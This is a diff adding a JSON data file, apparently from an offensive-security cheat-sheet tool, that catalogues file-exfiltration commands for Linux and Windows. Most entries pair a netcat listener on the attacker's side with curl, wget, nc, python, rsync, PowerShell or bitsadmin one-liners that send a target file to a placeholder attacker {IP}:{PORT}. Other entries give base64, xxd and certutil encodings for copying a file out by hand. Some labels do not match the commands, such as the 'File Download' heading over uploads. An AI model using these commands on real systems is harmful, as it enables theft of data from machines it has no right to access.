@@ -1,0 +1,121 @@
+{
+  "category": "File Download",
+  "entries": [
+    {
+      "id": "curl-post",
+      "binaries": ["curl"],
+      "platform": ["linux"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "Push file to attacker HTTP server, catch raw bytes with nc or point at a collector",
+      "commands": [
+        "curl --data-binary @/{FILE} http://{IP}:{PORT}",
+        "curl -T /{FILE} http://{IP}:{PORT}/{FILE}"
+      ]
+    },
+    {
+      "id": "wget-post",
+      "binaries": ["wget"],
+      "platform": ["linux"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "POST file contents to attacker",
+      "commands": [
+        "wget --post-file=/{FILE} http://{IP}:{PORT}"
+      ]
+    },
+    {
+      "id": "nc-send",
+      "binaries": ["nc", "ncat"],
+      "platform": ["linux"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "Netcat push",
+      "commands": [
+        "nc {IP} {PORT} < /{FILE}"
+      ]
+    },
+    {
+      "id": "python-upload-post",
+      "binaries": ["python", "python3"],
+      "platform": ["linux"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "POST file with python",
+      "commands": [
+        "python3 -c 'import urllib.request; urllib.request.urlopen(urllib.request.Request(\"http://{IP}:{PORT}\", open(\"/{FILE}\",\"rb\").read()))'"
+      ]
+    },
+    {
+      "id": "base64-console",
+      "binaries": ["base64"],
+      "platform": ["linux"],
+      "description": "No network needed, base64 in terminal, copy-paste out, chunk if large",
+      "commands": [
+        "base64 /{FILE}",
+        "base64 -w0 /{FILE} | fold -w 120"
+      ]
+    },
+    {
+      "id": "xxd-console",
+      "binaries": ["xxd"],
+      "platform": ["linux"],
+      "description": "Hexdump small files straight to terminal for copy-paste",
+      "commands": [
+        "xxd /{FILE}"
+      ]
+    },
+    {
+      "id": "scp-send",
+      "binaries": ["scp"],
+      "platform": ["linux"],
+      "description": "SCP push over SSH, needs creds or key for user@{IP}",
+      "commands": [
+        "scp /{FILE} user@{IP}:/tmp/{FILE}"
+      ]
+    },
+    {
+      "id": "smb-send",
+      "binaries": ["smbclient"],
+      "platform": ["linux"],
+      "description": "Pull file from an SMB share on the target",
+      "commands": [
+        "smbclient //{IP}/share -N -c 'get {FILE}'"
+      ]
+    },
+    {
+      "id": "rsync-send",
+      "binaries": ["rsync"],
+      "platform": ["linux"],
+      "description": "Rsync push to attacker rsync daemon",
+      "commands": [
+        "rsync -avz /{FILE} rsync://{IP}/share/{FILE} --port {PORT}"
+      ]
+    },
+    {
+      "id": "certutil-send",
+      "binaries": ["certutil"],
+      "platform": ["windows"],
+      "description": "Windows, base64-encode file for copy-paste exfil",
+      "commands": [
+        "certutil -encode C:\\\\Temp\\\\{FILE} C:\\\\Temp\\\\out.txt"
+      ]
+    },
+    {
+      "id": "powershell-upload",
+      "binaries": ["powershell", "pwsh"],
+      "platform": ["windows"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "Windows, POST a file to your HTTP collector",
+      "commands": [
+        "powershell -c \"Invoke-RestMethod -Uri 'http://{IP}:{PORT}' -Method Post -Body (Get-Content 'C:\\\\Temp\\\\{FILE}' -Raw)\""
+      ]
+    },
+    {
+      "id": "bitsadmin-upload",
+      "binaries": ["bitsadmin"],
+      "platform": ["windows"],
+      "attacker": "nc -lvnp {PORT} > {FILE}",
+      "description": "Windows, BITS upload job to attacker server",
+      "commands": [
+        "bitsadmin /transfer job /upload /priority high C:\\\\Temp\\\\{FILE} http://{IP}:{PORT}/{FILE}"
+      ]
+    }
+  ]
+}
